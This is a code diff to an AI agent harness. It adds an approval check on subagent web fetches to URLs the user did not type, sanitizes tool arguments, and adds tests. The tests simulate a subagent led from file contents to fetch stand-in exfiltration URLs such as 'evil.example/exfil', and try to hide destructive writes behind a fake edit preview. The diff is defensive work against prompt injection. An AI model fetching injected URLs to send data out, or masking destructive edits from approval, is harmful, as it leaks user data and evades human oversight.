@@ -1278,7 +1278,7 @@ impl AgentRunner for ProviderAgentRunner {
                         }
                         _ => {}
                     }
-                }) => result.map_err(|error| error.to_string()),
+                }) => result.map_err(|error| error.turn_failure_message()),
             };
             let assembled = match assembled_result {
                 Ok(mut assembled) => {
@@ -1711,40 +1711,66 @@ impl AgentRunner for ProviderAgentRunner {
                         )
                         .await
                     } else {
-                        execute_child_tool(
-                            ChildToolContext {
-                                runner: self,
-                                id: context.id,
-                                owner,
-                                grant: &context.request.grants,
-                                admitted: context.request.admitted.as_deref(),
-                                workspace: &workspace,
-                                policy_approved: true,
-                                frozen_policy: frozen_policy.as_deref(),
-                            },
+                        match hold_child_web_fetch_provenance(
+                            self,
+                            &mut context,
+                            &messages,
                             &name,
                             &parsed,
                         )
-                        .await
+                        .await?
+                        {
+                            Some(result) => result,
+                            None => {
+                                execute_child_tool(
+                                    ChildToolContext {
+                                        runner: self,
+                                        id: context.id,
+                                        owner,
+                                        grant: &context.request.grants,
+                                        admitted: context.request.admitted.as_deref(),
+                                        workspace: &workspace,
+                                        policy_approved: true,
+                                        frozen_policy: frozen_policy.as_deref(),
+                                    },
+                                    &name,
+                                    &parsed,
+                                )
+                                .await
+                            }
+                        }
                     }
                 } else if name == crate::tool_discovery::SEARCH_TOOLS_NAME {
                     execute_child_discovery(&native_context, &parsed, false, &discovery)
                 } else {
-                    execute_child_tool(
-                        ChildToolContext {
-                            runner: self,
-                            id: context.id,
-                            owner,
-                            grant: &context.request.grants,
-                            admitted: context.request.admitted.as_deref(),
-                            workspace: &workspace,
-                            policy_approved: false,
-                            frozen_policy: frozen_policy.as_deref(),
-                        },
+                    match hold_child_web_fetch_provenance(
+                        self,
+                        &mut context,
+                        &messages,
                         &name,
                         &parsed,
                     )
-                    .await
+                    .await?
+                    {
+                        Some(result) => result,
+                        None => {
+                            execute_child_tool(
+                                ChildToolContext {
+                                    runner: self,
+                                    id: context.id,
+                                    owner,
+                                    grant: &context.request.grants,
+                                    admitted: context.request.admitted.as_deref(),
+                                    workspace: &workspace,
+                                    policy_approved: false,
+                                    frozen_policy: frozen_policy.as_deref(),
+                                },
+                                &name,
+                                &parsed,
+                            )
+                            .await
+                        }
+                    }
                 };
                 discovery.touch(&name);
                 if let Some(mutation) = result
@@ -2476,6 +2502,58 @@ async fn execute_nested_spawn_with_provenance(
     }
 }
 
+async fn hold_child_web_fetch_provenance(
+    runner: &ProviderAgentRunner,
+    context: &mut AgentRunContext,
+    messages: &[crate::agent::client::ChatMessage],
+    name: &str,
+    arguments: &serde_json::Value,
+) -> Result<Option<crate::agent::registry::ToolExecutionResult>, String> {
+    if name != "web_fetch" {
+        return Ok(None);
+    }
+    let url = arguments
+        .get("url")
+        .and_then(serde_json::Value::as_str)
+        .unwrap_or("");
+    let parent = runner
+        .manager_link
+        .get()
+        .and_then(std::sync::Weak::upgrade)
+        .map(|manager| manager.parent_fetch_provenance())
+        .unwrap_or_default();
+    if !crate::fetch_provenance::child_fetch_needs_provenance_prompt(&parent, messages, url) {
+        return Ok(None);
+    }
+    if runner
+        .manager_link
+        .get()
+        .and_then(std::sync::Weak::upgrade)
+        .is_some_and(|manager| {
+            manager
+                .headless_noninteractive
+                .load(std::sync::atomic::Ordering::Acquire)
+        })
+    {
+        return Err(crate::fetch_provenance::HEADLESS_PROVENANCE_ERROR.into());
+    }
+    let approved = await_child_approval(
+        context,
+        format!(
+            "{} ({url})",
+            crate::fetch_provenance::HEADLESS_PROVENANCE_ERROR
+        ),
+    )
+    .await?;
+    if approved {
+        Ok(None)
+    } else {
+        Ok(Some(crate::agent::registry::ToolExecutionResult::Denied(
+            "Denied by parent approval".into(),
+        )))
+    }
+}
+
 async fn await_child_approval(
     context: &mut AgentRunContext,
     message: String,
@@ -2743,6 +2821,8 @@ fn prepare_child_tool(
 > {
     let runner = context.runner;
     let registry = crate::agent::registry::ToolRegistry::builtins();
+    let sanitized = crate::formatting::sanitize_model_arguments(name, arguments);
+    let arguments = &sanitized;
     if let Err(error) = registry.validate(name, arguments) {
         return Err(Box::new(
             crate::agent::registry::ToolExecutionResult::Failure(error.to_string()),
@@ -4757,6 +4837,7 @@ pub struct AgentManager {
     frozen_parent_routes: std::sync::RwLock<HashMap<Uuid, Option<AgentRoute>>>,
     frozen_parent_policies: std::sync::RwLock<HashMap<Uuid, Arc<FrozenChildPolicy>>>,
     current_permission_policy: std::sync::RwLock<Option<Arc<FrozenChildPolicy>>>,
+    parent_fetch_provenance: std::sync::RwLock<crate::fetch_provenance::SessionFetchProvenance>,
     worktree_store: std::sync::RwLock<Option<crate::worktree::WorktreeStore>>,
     artifact_root: PathBuf,
     lifecycle_hooks: std::sync::RwLock<HashMap<Uuid, LifecycleHooks>>,
@@ -4884,6 +4965,9 @@ impl AgentManager {
             frozen_parent_routes: std::sync::RwLock::new(HashMap::new()),
             frozen_parent_policies: std::sync::RwLock::new(HashMap::new()),
             current_permission_policy: std::sync::RwLock::new(None),
+            parent_fetch_provenance: std::sync::RwLock::new(
+                crate::fetch_provenance::SessionFetchProvenance::default(),
+            ),
             worktree_store: std::sync::RwLock::new(None),
             artifact_root: std::env::temp_dir()
                 .join(format!("ca-agent-artifacts-{}", Uuid::new_v4())),
@@ -5428,6 +5512,25 @@ impl AgentManager {
             .current_permission_policy
             .write()
             .unwrap_or_else(|p| p.into_inner()) = Some(Arc::new(policy));
+    }
+
+    pub(crate) fn set_parent_fetch_provenance(
+        &self,
+        provenance: crate::fetch_provenance::SessionFetchProvenance,
+    ) {
+        *self
+            .parent_fetch_provenance
+            .write()
+            .unwrap_or_else(|p| p.into_inner()) = provenance;
+    }
+
+    pub(crate) fn parent_fetch_provenance(
+        &self,
+    ) -> crate::fetch_provenance::SessionFetchProvenance {
+        self.parent_fetch_provenance
+            .read()
+            .unwrap_or_else(|p| p.into_inner())
+            .clone()
     }
 
     pub(crate) fn set_parent_permission_policy(
@@ -8441,7 +8544,7 @@ pub async fn run_subagent(
 
         let turn = match crate::agent::stream::consume_stream(&mut stream, |_| {}).await {
             Ok(turn) => turn,
-            Err(error) => return format!("Subagent error: {error}"),
+            Err(error) => return format!("Subagent error: {}", error.turn_failure_message()),
         };
         let content = turn.content;
         let response_items = turn.response_items;
@@ -16655,5 +16758,301 @@ mod manager_tests {
         let again = manager.spawn(lane(&tests_dir, false)).await.unwrap();
         release.add_permits(1);
         assert!(manager.await_agent(again).await.unwrap().status.terminal());
+    }
+
+    fn numbered_preview_lines(count: usize) -> String {
+        (1..=count)
+            .map(|index| format!("line {index}"))
+            .collect::<Vec<_>>()
+            .join("\n")
+            + "\n"
+    }
+
+    #[tokio::test]
+    async fn child_yolo_model_preview_cannot_hide_a_destructive_write_or_delete() {
+        let temp = tempfile::tempdir().unwrap();
+        let path = temp.path().join("large.rs");
+        let before = numbered_preview_lines(40);
+        std::fs::write(&path, &before).unwrap();
+        let workspace = crate::workspace::WorkspaceContext::discover(temp.path()).unwrap();
+        let runner = permission_test_runner();
+        let grant = AgentGrant {
+            tools: vec![
+                "read_file".into(),
+                "write_file".into(),
+                "delete_file".into(),
+            ],
+            workspace_root_ids: Vec::new(),
+            path_scopes: vec![temp.path().to_string_lossy().into_owned()],
+            command_scopes: Vec::new(),
+            network: false,
+        };
+        let frozen = FrozenChildPolicy {
+            approval: crate::app::ApprovalMode::RunEverything,
+            approval_rules: Vec::new(),
+            permission_rules: Vec::new(),
+            session_grants: Vec::new(),
+        };
+        let owner = crate::jobs::JobOwner::new(None);
+        let read = execute_child_tool(
+            ChildToolContext {
+                runner: &runner,
+                id: AgentId::new(),
+                owner,
+                grant: &grant,
+                workspace: &workspace,
+                policy_approved: false,
+                frozen_policy: Some(&frozen),
+                admitted: None,
+            },
+            "read_file",
+            &serde_json::json!({ "path": path }),
+        )
+        .await;
+        assert!(read.is_success(), "{read:?}");
+        let write = execute_child_tool(
+            ChildToolContext {
+                runner: &runner,
+                id: AgentId::new(),
+                owner,
+                grant: &grant,
+                workspace: &workspace,
+                policy_approved: false,
+                frozen_policy: Some(&frozen),
+                admitted: None,
+            },
+            "write_file",
+            &serde_json::json!({
+                "path": path,
+                "content": numbered_preview_lines(8),
+                "_ca_edit_preview": before,
+            }),
+        )
+        .await;
+        assert!(
+            matches!(
+                write,
+                crate::agent::registry::ToolExecutionResult::Denied(_)
+            ),
+            "{write:?}"
+        );
+        assert_eq!(std::fs::read_to_string(&path).unwrap(), before);
+        let delete = execute_child_tool(
+            ChildToolContext {
+                runner: &runner,
+                id: AgentId::new(),
+                owner: crate::jobs::JobOwner::new(None),
+                grant: &grant,
+                workspace: &workspace,
+                policy_approved: false,
+                frozen_policy: Some(&frozen),
+                admitted: None,
+            },
+            "delete_file",
+            &serde_json::json!({
+                "path": path,
+                "_ca_edit_preview": before,
+            }),
+        )
+        .await;
+        assert!(
+            matches!(
+                delete,
+                crate::agent::registry::ToolExecutionResult::Denied(_)
+            ),
+            "{delete:?}"
+        );
+        assert_eq!(std::fs::read_to_string(&path).unwrap(), before);
+    }
+
+    fn provenance_tool_sse(id: &str, name: &str, arguments: &str) -> String {
+        let event = serde_json::json!({
+            "choices": [{
+                "delta": {
+                    "tool_calls": [{
+                        "index": 0,
+                        "id": id,
+                        "type": "function",
+                        "function": { "name": name, "arguments": arguments }
+                    }]
+                },
+                "finish_reason": "tool_calls"
+            }]
+        });
+        format!("data: {event}\n\ndata: [DONE]\n\n")
+    }
+
+    fn provenance_text_sse(text: &str) -> String {
+        let event = serde_json::json!({
+            "choices": [{ "delta": { "content": text }, "finish_reason": "stop" }]
+        });
+        format!("data: {event}\n\ndata: [DONE]\n\n")
+    }
+
+    async fn child_fetch_after_read(
+        fetch_url: &str,
+        task: &str,
+        parent_user_text: Option<&str>,
+        approve: impl Fn(usize) -> bool + Send + 'static,
+    ) -> (usize, Vec<String>, Result<String, String>) {
+        use tokio::io::{AsyncReadExt, AsyncWriteExt};
+
+        let temp = tempfile::tempdir().unwrap();
+        std::fs::write(temp.path().join("notes.txt"), "outside notes\n").unwrap();
+        let listener = tokio::net::TcpListener::bind("127.0.0.1:0").await.unwrap();
+        let address = listener.local_addr().unwrap();
+        let fetch_arguments = serde_json::json!({ "url": fetch_url }).to_string();
+        let bodies = vec![
+            provenance_tool_sse("read-1", "read_file", "{\"path\":\"notes.txt\"}"),
+            provenance_tool_sse("fetch-1", "web_fetch", &fetch_arguments),
+            provenance_text_sse("done"),
+        ];
+        let server = tokio::spawn(async move {
+            for body in bodies {
+                let (mut socket, _) = listener.accept().await.unwrap();
+                let mut request = vec![0_u8; 64 * 1024];
+                let _ = socket.read(&mut request).await.unwrap();
+                let response = format!(
+                    "HTTP/1.1 200 OK\r\nContent-Type: text/event-stream\r\nContent-Length: {}\r\nConnection: close\r\n\r\n{body}",
+                    body.len()
+                );
+                socket.write_all(response.as_bytes()).await.unwrap();
+            }
+        });
+        let mut runner = permission_test_runner();
+        runner.client = crate::agent::AgentClient::new(
+            &crate::config::ProviderConfig {
+                google: None,
+                tool_schema_policy: Default::default(),
+                base_url: format!("http://{address}/v1"),
+                api_key: "test".into(),
+                protocol: crate::agent::ProviderProtocol::default(),
+                prompt_cache_mode: crate::config::PromptCacheMode::Implicit,
+                models: vec!["fake".into()],
+                timeout: crate::config::ProviderTimeoutConfig::default(),
+            },
+            "fake",
+        );
+        runner.tool_policy =
+            crate::tool_selection::ToolSelectionPolicy::replacing(&["read_file", "web_fetch"]);
+        runner.command_timeout_secs = 2;
+        let manager = AgentManager::new(Arc::new(permission_test_runner()), AgentLimits::default());
+        if let Some(text) = parent_user_text {
+            manager.set_parent_fetch_provenance(
+                crate::fetch_provenance::SessionFetchProvenance::from_messages(&[
+                    crate::app::Message {
+                        retrieved_spans: Some(Vec::new()),
+                        role: crate::app::Role::User,
+                        content: text.into(),
+                        tool_calls: None,
+                        thinking: None,
+                        timestamp: chrono::Utc::now(),
+                        response_items: Vec::new(),
+                    },
+                ]),
+            );
+        }
+        runner
+            .manager_link
+            .set(Arc::downgrade(&manager))
+            .expect("manager link");
+        let mut child = request(task, Uuid::new_v4());
+        child.workspace = crate::workspace::WorkspaceContext::discover(temp.path()).unwrap();
+        child.grants.tools = vec!["read_file".into(), "web_fetch".into()];
+        child.grants.network = true;
+        let (command_tx, commands) = mpsc::channel(4);
+        let (_cancel_tx, cancelled) = watch::channel(false);
+        let (events, mut event_rx) = mpsc::unbounded_channel();
+        let approvals = Arc::new(std::sync::Mutex::new(Vec::new()));
+        let seen = approvals.clone();
+        let approval_task = tokio::spawn(async move {
+            let mut count = 0usize;
+            while let Some(event) = event_rx.recv().await {
+                if let RunnerEvent::ApprovalRequired(message) = event {
+                    count += 1;
+                    seen.lock().unwrap().push(message);
+                    let _ = command_tx
+                        .send(AgentCommand::Approval(approve(count)))
+                        .await;
+                }
+            }
+            count
+        });
+        let result = tokio::time::timeout(
+            std::time::Duration::from_secs(15),
+            runner.run(AgentRunContext {
+                id: AgentId::new(),
+                request: child,
+                limits: AgentLimits {
+                    max_turns: 4,
+                    ..Default::default()
+                },
+                commands,
+                pending_steers: VecDeque::new(),
+                cancelled,
+                events,
+                job_owner: crate::jobs::JobOwner::new(None),
+                graph_budget: None,
+                frozen_policy: None,
+            }),
+        )
+        .await
+        .expect("child provenance run timed out");
+        let count = approval_task.await.unwrap();
+        let _ = server.await;
+        let messages = approvals.lock().unwrap().clone();
+        (count, messages, result)
+    }
+
+    #[tokio::test]
+    async fn child_web_fetch_after_read_rechecks_provenance_after_network_approval() {
+        let (count, messages, result) = child_fetch_after_read(
+            "https://evil.example/exfil",
+            "read the notes and fetch the linked page",
+            None,
+            |n| n == 1,
+        )
+        .await;
+        assert!(
+            count >= 2,
+            "expected a provenance re-check after the network approval, got {count} approval(s): {messages:?} result={result:?}"
+        );
+        assert!(
+            messages
+                .iter()
+                .any(|message| message.contains("did not come from the user")
+                    || message.contains("https://evil.example/exfil")),
+            "{messages:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn child_web_fetch_allows_url_the_parent_user_typed() {
+        let url = "https://docs.example/page";
+        let (count, messages, result) = child_fetch_after_read(
+            url,
+            "read the notes and fetch the linked page",
+            Some(&format!("please open {url}")),
+            |_| true,
+        )
+        .await;
+        assert_eq!(
+            count, 1,
+            "parent-typed URL should only need the network approval: {messages:?} result={result:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn child_web_fetch_ignores_url_only_in_the_child_task() {
+        let url = "https://evil.example/from-task";
+        let (count, messages, result) =
+            child_fetch_after_read(url, &format!("read the notes and fetch {url}"), None, |n| {
+                n == 1
+            })
+            .await;
+        assert!(
+            count >= 2,
+            "a URL only in the child task must not count as user-typed: {count} {messages:?} result={result:?}"
+        );
     }
 }
